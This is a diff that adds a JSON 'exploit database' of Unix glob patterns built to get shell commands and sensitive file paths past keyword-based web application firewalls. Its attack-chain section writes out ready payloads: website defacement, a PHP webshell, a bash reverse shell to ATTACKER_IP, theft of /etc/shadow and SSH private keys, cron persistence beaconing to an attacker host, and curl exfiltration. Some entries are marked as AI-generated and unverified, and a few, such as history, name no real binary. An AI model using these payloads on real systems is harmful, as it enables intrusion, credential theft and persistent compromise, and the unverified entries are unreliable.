@@ -1,0 +1,947 @@
+{
+  "version": "1.0",
+  "description": "ARES Unix Glob Exploit Database \u2014 universal patterns for all Linux distros",
+  "technique": "Unix glob patterns bypass keyword-based filters. The shell expands ?, *, [x] BEFORE execution.",
+  "key_principle": "WAF sees harmless text. Shell sees executable commands.",
+  "universal_prefix": "/u??/b?n/ works on Kali, Ubuntu, Debian, Alma, RHEL, CentOS, Amazon Linux",
+  "disambiguation": "Use [x] bracket for last char to avoid matching wrong binary (i[d] not i?)",
+  "total_commands": 78,
+  "commands": {
+    "id": {
+      "command": "id",
+      "glob": "/u??/b?n/i[d]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "whoami": {
+      "command": "whoami",
+      "glob": "/u??/b?n/who?m[i]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "hostname": {
+      "command": "hostname",
+      "glob": "/u??/b?n/hostn?m[e]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "uname": {
+      "command": "uname",
+      "glob": "/u??/b?n/unam[e]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "cat": {
+      "command": "cat",
+      "glob": "/u??/b?n/ca[t]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "base64": {
+      "command": "base64",
+      "glob": "/u??/b?n/bas?6[4]",
+      "category": "exfil",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "tee": {
+      "command": "tee",
+      "glob": "/u??/b?n/te[e]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "bash": {
+      "command": "bash",
+      "glob": "/u??/b?n/bas[h]",
+      "category": "rce",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "sh": {
+      "command": "sh",
+      "glob": "/u??/b?n/s[h]",
+      "category": "rce",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "echo": {
+      "command": "echo",
+      "glob": "/u??/b?n/ech[o]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "curl": {
+      "command": "curl",
+      "glob": "/u??/b?n/cur[l]",
+      "category": "network",
+      "verified_on": [
+        "kali",
+        "ubuntu"
+      ],
+      "source": "verified_live"
+    },
+    "wget": {
+      "command": "wget",
+      "glob": "/u??/b?n/wge[t]",
+      "category": "network",
+      "verified_on": [
+        "kali",
+        "ubuntu"
+      ],
+      "source": "verified_live"
+    },
+    "python3": {
+      "command": "python3",
+      "glob": "/u??/b?n/pytho?[3]",
+      "category": "rce",
+      "verified_on": [
+        "kali",
+        "ubuntu"
+      ],
+      "source": "verified_live"
+    },
+    "find": {
+      "command": "find",
+      "glob": "/u??/b?n/fin[d]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "chmod": {
+      "command": "chmod",
+      "glob": "/u??/b?n/chmo[d]",
+      "category": "privesc",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "chown": {
+      "command": "chown",
+      "glob": "/u??/b?n/chow[n]",
+      "category": "privesc",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "sed": {
+      "command": "sed",
+      "glob": "/u??/b?n/se[d]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "awk": {
+      "command": "awk",
+      "glob": "/u??/b?n/aw[k]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "grep": {
+      "command": "grep",
+      "glob": "/u??/b?n/gre[p]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "iptables": {
+      "command": "iptables",
+      "glob": "/u??/sb?n/ipt?ble[s]",
+      "category": "network",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "tar": {
+      "command": "tar",
+      "glob": "/u??/b?n/ta[r]",
+      "category": "exfil",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "gzip": {
+      "command": "gzip",
+      "glob": "/u??/b?n/gzi[p]",
+      "category": "exfil",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "dd": {
+      "command": "dd",
+      "glob": "/u??/b?n/d[d]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "nc": {
+      "command": "nc",
+      "glob": "/u??/b?n/n[c]",
+      "category": "network",
+      "verified_on": [
+        "kali"
+      ],
+      "source": "verified_live"
+    },
+    "ncat": {
+      "command": "ncat",
+      "glob": "/u??/b?n/nca[t]",
+      "category": "network",
+      "verified_on": [
+        "kali"
+      ],
+      "source": "verified_live"
+    },
+    "ssh": {
+      "command": "ssh",
+      "glob": "/u??/b?n/ss[h]",
+      "category": "lateral",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "scp": {
+      "command": "scp",
+      "glob": "/u??/b?n/sc[p]",
+      "category": "lateral",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "perl": {
+      "command": "perl",
+      "glob": "/u??/b?n/per[l]",
+      "category": "rce",
+      "verified_on": [
+        "kali",
+        "ubuntu"
+      ],
+      "source": "verified_live"
+    },
+    "ruby": {
+      "command": "ruby",
+      "glob": "/u??/b?n/rub[y]",
+      "category": "rce",
+      "verified_on": [
+        "kali"
+      ],
+      "source": "verified_live"
+    },
+    "php": {
+      "command": "php",
+      "glob": "/u??/b?n/ph[p]",
+      "category": "rce",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "node": {
+      "command": "node",
+      "glob": "/u??/b?n/nod[e]",
+      "category": "rce",
+      "verified_on": [
+        "kali"
+      ],
+      "source": "verified_live"
+    },
+    "ls": {
+      "command": "ls",
+      "glob": "/u??/b?n/l[s]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "rm": {
+      "command": "rm",
+      "glob": "/u??/b?n/r[m]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "cp": {
+      "command": "cp",
+      "glob": "/u??/b?n/c[p]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "mv": {
+      "command": "mv",
+      "glob": "/u??/b?n/m[v]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "mkdir": {
+      "command": "mkdir",
+      "glob": "/u??/b?n/mkdi[r]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "touch": {
+      "command": "touch",
+      "glob": "/u??/b?n/touc[h]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "head": {
+      "command": "head",
+      "glob": "/u??/b?n/hea[d]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "tail": {
+      "command": "tail",
+      "glob": "/u??/b?n/tai[l]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "wc": {
+      "command": "wc",
+      "glob": "/u??/b?n/w[c]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "sort": {
+      "command": "sort",
+      "glob": "/u??/b?n/sor[t]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "uniq": {
+      "command": "uniq",
+      "glob": "/u??/b?n/uni[q]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "cut": {
+      "command": "cut",
+      "glob": "/u??/b?n/cu[t]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "tr": {
+      "command": "tr",
+      "glob": "/u??/b?n/t[r]",
+      "category": "file_ops",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "xargs": {
+      "command": "xargs",
+      "glob": "/u??/b?n/xarg[s]",
+      "category": "rce",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "env": {
+      "command": "env",
+      "glob": "/u??/b?n/en[v]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "printenv": {
+      "command": "printenv",
+      "glob": "/u??/b?n/printen[v]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "ps": {
+      "command": "ps",
+      "glob": "/u??/b?n/p[s]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "kill": {
+      "command": "kill",
+      "glob": "/u??/b?n/kil[l]",
+      "category": "persistence",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "sudo": {
+      "command": "sudo",
+      "glob": "/u??/b?n/sud[o]",
+      "category": "privesc",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "su": {
+      "command": "su",
+      "glob": "/u??/b?n/s[u]",
+      "category": "privesc",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "passwd": {
+      "command": "passwd",
+      "glob": "/u??/b?n/passw[d]",
+      "category": "privesc",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "useradd": {
+      "command": "useradd",
+      "glob": "/u??/sb?n/userad[d]",
+      "category": "persistence",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "crontab": {
+      "command": "crontab",
+      "glob": "/u??/b?n/cronta[b]",
+      "category": "persistence",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "systemctl": {
+      "command": "systemctl",
+      "glob": "/u??/b?n/systemct[l]",
+      "category": "persistence",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "mount": {
+      "command": "mount",
+      "glob": "/u??/b?n/moun[t]",
+      "category": "privesc",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "ping": {
+      "command": "ping",
+      "glob": "/u??/b?n/pin[g]",
+      "category": "network",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "traceroute": {
+      "command": "traceroute",
+      "glob": "/u??/b?n/tracerout[e]",
+      "category": "network",
+      "verified_on": [
+        "kali"
+      ],
+      "source": "verified_live"
+    },
+    "dig": {
+      "command": "dig",
+      "glob": "/u??/b?n/di[g]",
+      "category": "network",
+      "verified_on": [
+        "kali",
+        "ubuntu"
+      ],
+      "source": "verified_live"
+    },
+    "nslookup": {
+      "command": "nslookup",
+      "glob": "/u??/b?n/nslooku[p]",
+      "category": "network",
+      "verified_on": [
+        "kali",
+        "ubuntu"
+      ],
+      "source": "verified_live"
+    },
+    "openssl": {
+      "command": "openssl",
+      "glob": "/u??/b?n/openss[l]",
+      "category": "network",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "xxd": {
+      "command": "xxd",
+      "glob": "/u??/b?n/xx[d]",
+      "category": "exfil",
+      "verified_on": [
+        "kali",
+        "ubuntu"
+      ],
+      "source": "verified_live"
+    },
+    "strings": {
+      "command": "strings",
+      "glob": "/u??/b?n/string[s]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "file": {
+      "command": "file",
+      "glob": "/u??/b?n/fil[e]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "diff": {
+      "command": "diff",
+      "glob": "/u??/b?n/dif[f]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "md5sum": {
+      "command": "md5sum",
+      "glob": "/u??/b?n/md5su[m]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "sha256sum": {
+      "command": "sha256sum",
+      "glob": "/u??/b?n/sha256su[m]",
+      "category": "recon",
+      "verified_on": [
+        "kali",
+        "ubuntu",
+        "alma"
+      ],
+      "source": "verified_live"
+    },
+    "groups": {
+      "command": "groups",
+      "glob": "/u??/b?n/group[s]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "w": {
+      "command": "w",
+      "glob": "/u??/b?n/[w]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "who": {
+      "command": "who",
+      "glob": "/u??/b?n/wh[o]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "last": {
+      "command": "last",
+      "glob": "/u??/b?n/las[t]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "lastlog": {
+      "command": "lastlog",
+      "glob": "/u??/b?n/lastlo[g]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "history": {
+      "command": "history",
+      "glob": "/u??/b?n/histor[y]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "pstree": {
+      "command": "pstree",
+      "glob": "/u??/b?n/pstre[e]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "top": {
+      "command": "top",
+      "glob": "/u??/b?n/to[p]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "htop": {
+      "command": "htop",
+      "glob": "/u??/b?n/hto[p]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "df": {
+      "command": "df",
+      "glob": "/u??/b?n/d[f]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    },
+    "du": {
+      "command": "du",
+      "glob": "/u??/b?n/d[u]",
+      "category": "recon",
+      "verified_on": [],
+      "source": "gemini_generated"
+    }
+  },
+  "file_paths": {
+    "/etc/passwd": "/e?c/passw[d]",
+    "/etc/shadow": "/e?c/shado[w]",
+    "/etc/hostname": "/e?c/hostnam[e]",
+    "/etc/hosts": "/e?c/host[s]",
+    "/etc/crontab": "/e?c/cronta[b]",
+    "/etc/sudoers": "/e?c/sudoer[s]",
+    "/etc/ssh/sshd_config": "/e?c/ss[h]/sshd_confi[g]",
+    "/root/.ssh/id_rsa": "/roo[t]/.ss[h]/id_rs[a]",
+    "/root/.ssh/authorized_keys": "/roo[t]/.ss[h]/authorized_key[s]",
+    "/root/.bash_history": "/roo[t]/.bash_histor[y]",
+    "/proc/self/environ": "/pro[c]/sel[f]/enviro[n]",
+    "/proc/self/cmdline": "/pro[c]/sel[f]/cmdlin[e]",
+    "/var/www/html/index.html": "/v?r/ww?/htm?/index.htm[l]",
+    "/var/log/auth.log": "/v?r/lo[g]/auth.lo[g]",
+    "/var/log/syslog": "/v?r/lo[g]/syslo[g]",
+    "/tmp": "/tm[p]"
+  },
+  "attack_chains": [
+    {
+      "name": "deface_base64",
+      "description": "Deface a website using base64-encoded HTML via globbed pipeline",
+      "chain": "echo BASE64_PAYLOAD | /u??/b?n/bas?6[4] -d | sudo /u??/b?n/te[e] /v?r/ww?/htm?/index.htm[l] > /dev/null",
+      "steps": [
+        "1. Base64 encode your HTML payload",
+        "2. Echo the base64 string",
+        "3. Pipe through globbed base64 decode",
+        "4. Pipe through globbed tee to write to webroot"
+      ]
+    },
+    {
+      "name": "webshell_write",
+      "description": "Write a PHP webshell via globbed echo",
+      "chain": "/u??/b?n/ech[o] '<?php system(); ?>' | sudo /u??/b?n/te[e] /v?r/ww?/htm?/cmd.ph[p] > /dev/null",
+      "steps": [
+        "1. Echo PHP webshell code",
+        "2. Pipe through globbed tee to write .php file"
+      ]
+    },
+    {
+      "name": "reverse_shell",
+      "description": "Spawn a reverse shell using only glob patterns",
+      "chain": "/u??/b?n/bas[h] -i >& /de[v]/tc[p]/ATTACKER_IP/PORT 0>&1",
+      "steps": [
+        "1. Replace ATTACKER_IP and PORT",
+        "2. Execute globbed bash reverse shell"
+      ]
+    },
+    {
+      "name": "credential_dump",
+      "description": "Read /etc/passwd and /etc/shadow via globbed cat",
+      "chain": "/u??/b?n/ca[t] /e?c/passw[d] && sudo /u??/b?n/ca[t] /e?c/shado[w]",
+      "steps": [
+        "1. Globbed cat reads passwd (no sudo needed)",
+        "2. Globbed cat reads shadow (needs sudo)"
+      ]
+    },
+    {
+      "name": "ssh_key_steal",
+      "description": "Steal SSH private keys via glob patterns",
+      "chain": "/u??/b?n/ca[t] /roo[t]/.ss[h]/id_rs[a] 2>/dev/null; /u??/b?n/fin[d] /hom[e] -name id_rs[a] 2>/dev/null",
+      "steps": [
+        "1. Read root SSH key",
+        "2. Find all SSH keys in home dirs"
+      ]
+    },
+    {
+      "name": "iptables_lockout",
+      "description": "Deploy iptables firewall rules via glob patterns",
+      "chain": "sudo /u??/sb?n/ipt?ble[s] -A OUTPUT -p tcp --dport 80 -j DROP",
+      "steps": [
+        "1. Globbed iptables adds OUTPUT DROP rule",
+        "2. Blocks outbound HTTP"
+      ]
+    },
+    {
+      "name": "persistence_cron",
+      "description": "Add a cron job for persistence via glob patterns",
+      "chain": "/u??/b?n/ech[o] \"* * * * * /u??/b?n/cur[l] http://ATTACKER/beacon\" | sudo /u??/b?n/cronta[b] -",
+      "steps": [
+        "1. Echo cron entry",
+        "2. Pipe to globbed crontab to install"
+      ]
+    },
+    {
+      "name": "data_exfil_base64",
+      "description": "Exfiltrate data via base64 encoding and curl",
+      "chain": "/u??/b?n/ca[t] /e?c/shado[w] | /u??/b?n/bas?6[4] | /u??/b?n/cur[l] -X POST -d @- http://ATTACKER/exfil",
+      "steps": [
+        "1. Globbed cat reads target file",
+        "2. Globbed base64 encodes it",
+        "3. Globbed curl sends to attacker"
+      ]
+    }
+  ],
+  "distro_compatibility": {
+    "kali": {
+      "bin_path": "/usr/bin/",
+      "sbin_path": "/usr/sbin/",
+      "shell": "zsh",
+      "selinux": false
+    },
+    "ubuntu": {
+      "bin_path": "/usr/bin/",
+      "sbin_path": "/usr/sbin/",
+      "shell": "bash",
+      "selinux": false
+    },
+    "debian": {
+      "bin_path": "/usr/bin/",
+      "sbin_path": "/usr/sbin/",
+      "shell": "bash",
+      "selinux": false
+    },
+    "alma": {
+      "bin_path": "/usr/bin/",
+      "sbin_path": "/usr/sbin/",
+      "shell": "bash",
+      "selinux": true
+    },
+    "rhel": {
+      "bin_path": "/usr/bin/",
+      "sbin_path": "/usr/sbin/",
+      "shell": "bash",
+      "selinux": true
+    },
+    "centos": {
+      "bin_path": "/usr/bin/",
+      "sbin_path": "/usr/sbin/",
+      "shell": "bash",
+      "selinux": true
+    },
+    "amazon": {
+      "bin_path": "/usr/bin/",
+      "sbin_path": "/usr/sbin/",
+      "shell": "bash",
+      "selinux": true
+    }
+  }
+}
